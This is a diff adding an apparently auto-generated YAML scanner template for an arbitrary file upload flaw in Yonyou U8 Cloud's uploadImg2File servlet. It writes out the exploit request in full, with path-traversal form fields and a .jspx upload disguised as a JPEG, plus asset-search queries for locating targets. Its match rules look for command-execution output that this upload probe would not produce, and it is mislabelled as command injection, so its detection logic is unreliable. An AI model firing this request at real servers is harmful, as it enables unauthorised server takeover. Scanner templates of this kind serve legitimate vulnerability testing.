@@ -1,0 +1,154 @@
+Id:
+VulnIde: 'vuln-Tss-5189'
+Name: '用友U8ClouduploadImg2File任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/hrss/servlet/uploadImg2File'
+    Headers: |-
+      Content-Type: multipart/form-data;    boundary=----WebKitFormBoundary6veAfRuWsMCxTodB
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Cookie: JSESSIONID=882076295B79AA8C024D8F4FC5DDFF97.server; JSESSIONID=C717FE1B698660C55A9897A4D6A41177.server
+    PostData: |-
+      ------WebKitFormBoundary6veAfRuWsMCxTodB
+      Content-Disposition: form-data; name="x"
+      ../
+      ------WebKitFormBoundary6veAfRuWsMCxTodB
+      Content-Disposition: form-data; name="y"
+      ../
+      ------WebKitFormBoundary6veAfRuWsMCxTodB
+      Content-Disposition: form-data; name="w"
+      ../
+      ------WebKitFormBoundary6veAfRuWsMCxTodB
+      Content-Disposition: form-data; name="h"
+      ../
+      ------WebKitFormBoundary6veAfRuWsMCxTodB
+      Content-Disposition: form-data; name="txtFileName"; filename="stc.jspx"
+      Content-Type: image/jpeg
+      123
+      ------WebKitFormBoundary6veAfRuWsMCxTodB--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友U8ClouduploadImg2File任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E用友U8 Cloud uploadImg2File 任意文件上传漏洞%3C/h1%3E
+  %3Ch1%3E一、漏洞描述%3C/h1%3E
+  %3Cp%3E用友U8 cloud前台任意文件上传导致远程命令执行漏洞。未经授权攻击者通过漏洞上传任意文件，最终可以获取服务器权限。%3C/p%3E
+  %3Ch1%3E二、影响版本%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E用友U8 Cloud%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterapp.name="用友 U8 Cloud"%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530241763514.png" alt="image"%3E%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E登录页面%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530242167200.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /hrss/servlet/uploadImg2File HTTP/1.1
+  Host: xx.xx.xx.xx
+  Content-Length: 651
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  Content-Type: multipart/form-data; boundary=----WebKitFormBoundary6veAfRuWsMCxTodB
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+  Cookie: JSESSIONID=8
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7618）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107618
+  https://www.yuque.com/xiaokp7/ocvun2/zksc32uu5wgqwrre
+  https://www.yuque.com/xiaokp7/ocvun2/zksc32uu5wgqwrre%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718530241763514.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8ClouduploadImg2File任意文件上传漏洞
+    Description: |
+      【语料描述】用友U8ClouduploadImg2File任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E用友U8 Cloud uploadImg2File 任意文件上传漏洞%3C/h1%3E
+      %3Ch1%3E一、漏洞描述%3C/h1%3E
+      %3Cp%3E用友U8 cloud前台任意文件上传导致远程命令执行漏洞。未经授权攻击者通过漏洞上传任意文件，最终可以获取服务器权限。%3C/p%3E
+      %3Ch1%3E二、影响版本%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E用友U8 Cloud%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterapp.name="用友 U8 Cloud"%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530241763514.png" alt="image"%3E%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E登录页面%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718530242167200.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /hrss/servlet/uploadImg2File HTTP/1.1
+      Host: xx.xx.xx.xx
+      Content-Length: 651
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundary6veAfRuWsMCxTodB
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+      Cookie: JSESSIONID=8
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7618）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7618)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7618). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
